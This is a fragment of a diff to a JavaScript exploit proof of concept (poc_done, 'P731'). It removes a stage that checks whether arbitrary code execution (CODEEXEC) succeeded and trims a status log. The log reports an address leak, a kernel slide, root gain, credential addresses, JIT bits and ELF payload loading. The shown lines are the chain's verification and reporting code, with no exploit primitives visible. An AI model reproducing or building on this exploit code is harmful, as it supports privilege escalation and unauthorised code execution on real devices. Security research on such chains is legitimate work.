-        q.jxMem = mem;
-        q.jxMemOk = (mem === P731_MAGIC && magicOut === P731_MAGIC);
-        q.jxRetOk = (raw64 === P731_RET_HOME);
-        q.jxPidOk = (pidRet === BigInt(q.pid));
-        q.jxNotifyOk = (notifyRet === 0n);
-        q.jxSumOk = (sum === P731_LOOP_SUM);
-        q.jxOk = q.jxMemOk && q.jxRetOk && q.jxPidOk && q.jxNotifyOk && q.jxSumOk;
-        toVerify();
-        p731Sync('P731JX', `step=call|eax=0x${(eax >>> 0).toString(16)}|ret=0x${raw64.toString(16)}|retOk=${q.jxRetOk ? 1 : 0}|pid=${q.pid}|pidRet=${pidRet}|pidOk=${q.jxPidOk ? 1 : 0}|notifyRet=${notifyRet}|notifyOk=${q.jxNotifyOk ? 1 : 0}|sum=${sum}|sumOk=${q.jxSumOk ? 1 : 0}|mem=0x${mem.toString(16)}|magicOut=0x${magicOut.toString(16)}|memOk=${q.jxMemOk ? 1 : 0}|CODEEXEC=${q.jxOk ? 1 : 0}|err=${err}|phase=${q.phase}`);
-        return false;
-      }
-      toVerify();
-      p731Sync('P731JX', `step=unknown:${q.jxStep}|phase=${q.phase}|err=${err}`);
       return false;
     }
     if (ph === 'elf') {
@@ -2347,7 +2074,7 @@ function poc_done() {
       if (q.cleanupN > 0) q.cleanupCur = q.cleanupStartUsed + q.cleanupN;
       const err = p731ReadErrno(v, q);
       if (R === P731_ROUNDS - 1) {
-        p731Sync('P731$', `leak=${q.leak}|slide=0x${q.slide.toString(16)}|ready=${q.exploitReady ? 1 : 0}|hit=${q.hitFd}|rootOk=${q.rootOk ? 1 : 0}|pid=${q.pid}|dmap=0x${q.dmapBase.toString(16)}|alias=0x${q.dmapAlias.toString(16)}|pageOk=${q.pageOk ? 1 : 0}|aliasOk=${q.aliasOk ? 1 : 0}|verifyOk=${q.verifyOk ? 1 : 0}|rootFinal=${q.dbgRootFinal ? 1 : 0}|cleanup=${q.cleanupCur}|rangeEnd=${q.cleanupEnd}|testOk=${q.testOk ? 1 : 0}|copyOk=${q.pageCopyOk ? 1 : 0}|gpuDirect=${q.gpuDirectOk ? 1 : 0}|liveCred=0x${q.liveCred.toString(16)}|jitBits=${q.jitBitsOk ? 1 : 0}|jxOk=${q.jxOk ? 1 : 0}|elfOk=${q.elfOk ? 1 : 0}|jxRet=0x${q.jxRet.toString(16)}|jxRetOk=${q.jxRetOk ? 1 : 0}|jxPidOk=${q.jxPidOk ? 1 : 0}|jxNotifyOk=${q.jxNotifyOk ? 1 : 0}|jxSumOk=${q.jxSumOk ? 1 : 0}|jxMem=0x${q.jxMem.toString(16)}|elfAttempt=${q.elfAttempted ? 1 : 0}|elfArgOk=${q.elfArgOk ? 1 : 0}|secflags=0x${(q.payloadoutVal >>> 0).toString(16)}|elfRelocs=${q.elfRelocs}|stubStatus=${q.stubStatus}|elfLinked=${q.elfLinked ? 1 : 0}|efKpipe=0x${q.efKpipe.toString(16)}|dlsym=0x${(q.dlsymAddr >>> 0).toString(16)}|phase=${q.phase}|err=${err}`);
+        p731Sync('P731$', `leak=${q.leak}|slide=0x${q.slide.toString(16)}|ready=${q.exploitReady ? 1 : 0}|hit=${q.hitFd}|rootOk=${q.rootOk ? 1 : 0}|pid=${q.pid}|dmap=0x${q.dmapBase.toString(16)}|alias=0x${q.dmapAlias.toString(16)}|pageOk=${q.pageOk ? 1 : 0}|aliasOk=${q.aliasOk ? 1 : 0}|verifyOk=${q.verifyOk ? 1 : 0}|rootFinal=${q.dbgRootFinal ? 1 : 0}|cleanup=${q.cleanupCur}|rangeEnd=${q.cleanupEnd}|testOk=${q.testOk ? 1 : 0}|copyOk=${q.pageCopyOk ? 1 : 0}|gpuDirect=${q.gpuDirectOk ? 1 : 0}|elfAttempt=${q.elfAttempted ? 1 : 0}|elfArgOk=${q.elfArgOk ? 1 : 0}|secflags=0x${(q.payloadoutVal >>> 0).toString(16)}|elfRelocs=${q.elfRelocs}|stubStatus=${q.stubStatus}|elfLinked=${q.elfLinked ? 1 : 0}|efKpipe=0x${q.efKpipe.toString(16)}|dlsym=0x${(q.dlsymAddr >>> 0).toString(16)}|phase=${q.phase}|err=${err}`);
         return true;
       }
       return false;
